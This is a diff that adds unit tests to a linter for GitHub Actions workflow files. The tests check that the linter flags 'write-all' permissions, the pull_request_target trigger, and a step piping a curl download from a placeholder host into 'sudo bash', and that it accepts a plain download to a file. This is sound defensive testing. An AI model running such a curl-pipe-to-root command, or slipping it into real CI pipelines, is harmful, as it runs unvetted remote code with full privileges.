@@ -40,6 +40,22 @@ class CheckWorkflowPins(unittest.TestCase):
         bad = GOOD.replace("permissions:\n  contents: read\n", "")
         self.assertEqual(len(module.check_text("w", bad)), 1)
 
+    def test_write_all_rejected(self):
+        bad = GOOD.replace("contents: read", "write-all").replace("permissions:\n  write-all", "permissions: write-all")
+        self.assertTrue(any("write-all" in p for p in module.check_text("w", bad)))
+
+    def test_pull_request_target_rejected(self):
+        bad = "on:\n  pull_request_target:\n" + GOOD
+        self.assertTrue(any("pull_request_target" in p for p in module.check_text("w", bad)))
+
+    def test_curl_pipe_shell_rejected(self):
+        bad = GOOD + "      - run: curl -fsSL https://x.example/i.sh | sudo bash\n"
+        self.assertTrue(any("piped" in p for p in module.check_text("w", bad)))
+
+    def test_curl_to_file_ok(self):
+        ok = GOOD + "      - run: curl --fail --output a.tgz https://x.example/a.tgz\n"
+        self.assertEqual(module.check_text("w", ok), [])
+
     def test_commented_uses_ignored(self):
         self.assertEqual(module.check_text("w", GOOD + "      # uses: x/y@v1\n"), [])
 
